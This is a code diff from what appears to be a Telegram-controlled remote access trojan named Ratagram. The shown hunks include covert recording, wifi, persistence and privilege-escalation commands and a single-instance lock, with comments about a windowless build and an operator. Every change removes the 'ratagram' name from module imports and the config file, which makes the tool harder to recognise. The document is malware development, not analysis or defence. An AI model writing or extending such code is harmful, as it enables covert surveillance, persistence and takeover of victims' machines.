@@ -24,10 +24,10 @@ import zipfile
 
 import requests
 
-import ratagram_mp4
-from ratagram_common import run_command, safe_name
+import mp4
+from common import run_command, safe_name
 
-CONFIG_NAME = "ratagram.env"
+CONFIG_NAME = ".env"
 # A template shipped in a build must never be used as a live setting: polling
 # the API with "PASTE_BOT_TOKEN_HERE" returns 401 forever, with nothing visible
 # to explain it - especially in a windowless build.
@@ -886,11 +886,11 @@ def _as_samples(frames):
     samples = []
     for index, (jpeg, stamp, _size) in enumerate(frames):
         if index + 1 < len(frames):
-            delta = int(round((frames[index + 1][1] - stamp) * ratagram_mp4.TIMESCALE))
+            delta = int(round((frames[index + 1][1] - stamp) * mp4.TIMESCALE))
         else:
             # The last frame has no successor, so reuse the previous gap; a zero
             # duration is read as a dropped frame by some demuxers.
-            delta = samples[-1][1] if samples else ratagram_mp4.TIMESCALE // 10
+            delta = samples[-1][1] if samples else mp4.TIMESCALE // 10
         samples.append((jpeg, max(1, delta)))
     return samples
 
@@ -948,7 +948,7 @@ def cmd_record(rest):
                     "unlocked and visible to this session"
                 )
             width, height = frames[0][2]
-            ratagram_mp4.write_mjpeg_mp4(target, _as_samples(frames), width, height)
+            mp4.write_mjpeg_mp4(target, _as_samples(frames), width, height)
             engine = "mjpeg"
             # Do not pretend this is a normal video: a phone gallery decodes
             # mjpeg-in-mp4 to black, and the operator would have no idea why.
@@ -1295,7 +1295,7 @@ def cmd_wifi():
 
 def cmd_persist(rest):
     try:
-        import ratagram_persist as persistence
+        import persist as persistence
     except Exception as exc:  # noqa: BLE001
         return "persistence module unavailable: %s" % exc
 
@@ -1356,11 +1356,11 @@ def cmd_persist(rest):
 
 def cmd_privesc():
     try:
-        import ratagram_privesc
+        import privesc
     except Exception as exc:  # noqa: BLE001
         return "privesc module unavailable: %s" % exc
     try:
-        return _clip(ratagram_privesc.report(), 4000)
+        return _clip(privesc.report(), 4000)
     except Exception as exc:  # noqa: BLE001
         return "privesc check failed: %s" % exc
 
@@ -1668,7 +1668,7 @@ def main():
     # never both run.
     lock = None
     try:
-        from ratagram_persist import SingleInstance
+        from persist import SingleInstance
 
         lock = SingleInstance("RatagramTelegram")
         if not lock.acquire():
